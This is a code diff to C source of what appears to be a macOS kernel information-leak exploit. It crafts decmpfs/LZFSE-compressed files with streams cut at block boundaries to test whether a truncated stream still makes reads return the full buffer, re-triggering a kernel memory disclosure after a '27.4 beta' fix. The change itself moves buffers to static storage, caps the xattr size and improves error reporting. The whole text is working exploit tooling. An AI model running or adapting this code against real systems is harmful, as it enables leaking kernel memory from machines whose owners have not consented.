@@ -7,12 +7,11 @@
  *
  * 27.4 beta: decmpfs no longer over-reports for that shape (reads return 0),
  * but it still decodes and serves well-formed compressed files of any
- * decmpfs type and libcompression algorithm. This version probes the
- * multi-block shapes the old technique never used: a large pseudo-random
- * input produces a long stream of many blocks, and the read is attempted
- * with the stream cut at each later block boundary - if the decoder still
- * reports the full destination size when the final block is truncated, the
- * read spans the whole buffer again and the leak is back.
+ * decmpfs type and libcompression algorithm. This version probes cuts
+ * across the stream - if the decoder still reports the full destination
+ * size when a block is truncated, the leak is back. Buffers are static to
+ * keep the disclosure thread's stack small, and xattrs stay within the
+ * inline limit.
  */
 #define _DARWIN_C_SOURCE
 #include <compression.h>
@@ -35,6 +34,7 @@
 
 #define SIZE    65536u  /* uncompressed_size */
 #define MAXMISS 64      /* consecutive failed reads that mean it is fixed */
+#define XMAX    3800u   /* safe inline xattr budget */
 
 const char *leak_usage = "<writable dir>";
 const char *leak_unit = "read";
@@ -43,6 +43,9 @@ size_t leak_cap = SIZE;
 size_t leak_kpage_off = 0;
 
 static unsigned char plain[SIZE];
+static unsigned char stream[SIZE + 4096];
+static unsigned char probe[SIZE];
+static unsigned char x[16 + XMAX];
 static char path[1024];
 static int fd = -1;
 static void *map = MAP_FAILED;
@@ -56,8 +59,6 @@ const char *leak_last_error(void)
 
 int leak_setup(int argc, char **argv)
 {
-	unsigned char stream[SIZE + 4096];
-	unsigned char x[16 + 4096];
 	uint32_t magic = 0x636d7066, type = 11;  /* 'fpmc', LZFSE in the xattr */
 	uint64_t usize = SIZE;
 	size_t slen;
@@ -65,6 +66,7 @@ int leak_setup(int argc, char **argv)
 
 	if (argc < 1) {
 		fprintf(stderr, "need %s\n", leak_usage);
+		snprintf(lastErr, sizeof lastErr, "no writable dir");
 		return 2;
 	}
 
@@ -82,16 +84,16 @@ int leak_setup(int argc, char **argv)
 		fprintf(stderr, "%s\n", lastErr);
 		return 2;
 	}
-	printf("[1] LZFSE stream for %u bytes: %zu bytes\n", SIZE, slen);
 
-	/* collect cut candidates: every 1 KiB into the payload, plus any later
-	 * block boundary - the stream may be one big uncompressed block, so
-	 * cutting inside its payload is the shape to probe */
+	/* collect cut candidates: every 1 KiB into the payload, plus block
+	 * boundaries, keeping the xattr within the inline budget */
 	unsigned cuts[48];
 	unsigned ncuts = 0;
-	for (size_t off = 8; off + 8 < slen && ncuts < 48; off += 1024)
+	for (size_t off = 8; off + 8 < slen && off <= XMAX && ncuts < 48;
+	    off += 1024)
 		cuts[ncuts++] = (unsigned)off;
-	for (size_t off = 4; off + 8 < slen && ncuts < 46; off += 4) {
+	for (size_t off = 4; off + 8 < slen && off <= XMAX && ncuts < 46;
+	    off += 4) {
 		uint32_t word;
 		memcpy(&word, stream + off, 4);
 		if (word != 0x6e767862u && word != 0x2d767862u &&
@@ -102,8 +104,9 @@ int leak_setup(int argc, char **argv)
 	}
 	if (!ncuts) {
 		snprintf(lastErr, sizeof lastErr,
-		    "no cuts: len %zu head %.8x%.8x", slen,
-		    (unsigned)memcmp(stream, stream, 0) ? 0 : 0, 0);
+		    "no cuts: len %zu head %02x%02x%02x%02x%02x%02x%02x%02x",
+		    slen, stream[0], stream[1], stream[2], stream[3],
+		    stream[4], stream[5], stream[6], stream[7]);
 		fprintf(stderr, "%s\n", lastErr);
 		return 2;
 	}
@@ -133,7 +136,6 @@ int leak_setup(int argc, char **argv)
 			leak_teardown();
 			continue;
 		}
-		unsigned char probe[SIZE];
 		memset(probe, 0, sizeof probe);
 		msync(map, SIZE, MS_INVALIDATE);
 		ssize_t got = pread(fd, probe, SIZE, 0);
